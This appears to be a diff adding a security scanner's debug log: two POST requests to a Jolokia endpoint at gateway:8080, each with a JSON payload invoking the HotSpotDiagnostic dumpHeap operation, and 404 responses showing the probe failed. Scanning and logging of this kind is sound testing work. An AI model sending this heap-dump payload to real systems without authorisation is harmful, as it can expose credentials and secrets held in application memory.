@@ -1,0 +1,58 @@
+[jolokia-heap-info-disclosure] Dumped HTTP request for http://gateway:8080/jolokia/
+
+
+POST /jolokia/ HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:123.0) Gecko/20100101 Firefox/123.0
+Connection: close
+Content-Length: 174
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+
+{
+   "type":"EXEC",
+   "mbean":"com.sun.management:type=HotSpotDiagnostic",
+   "operation":"dumpHeap",
+   "arguments":[
+      "/tmp1234/test1.hprof",
+      0
+   ]
+}
+[jolokia-heap-info-disclosure] Dumped HTTP response http://gateway:8080/jolokia/
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 139
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:07.673+00:00","path":"/jolokia/","status":404,"error":"Not Found","message":null,"requestId":"97f9b670-354"}
+[jolokia-heap-info-disclosure] Dumped HTTP request for http://gateway:8080/jolokia/
+
+
+POST /jolokia/ HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_4_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.1.15
+Connection: close
+Content-Length: 174
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+
+{
+   "type":"EXEC",
+   "mbean":"com.sun.management:type=HotSpotDiagnostic",
+   "operation":"dumpHeap",
+   "arguments":[
+      "/tmp1234/test1.hprof",
+      0
+   ]
+}
+[jolokia-heap-info-disclosure] Dumped HTTP response http://gateway:8080/jolokia/
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 139
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:10.691+00:00","path":"/jolokia/","status":404,"error":"Not Found","message":null,"requestId":"94769ffa-480"}
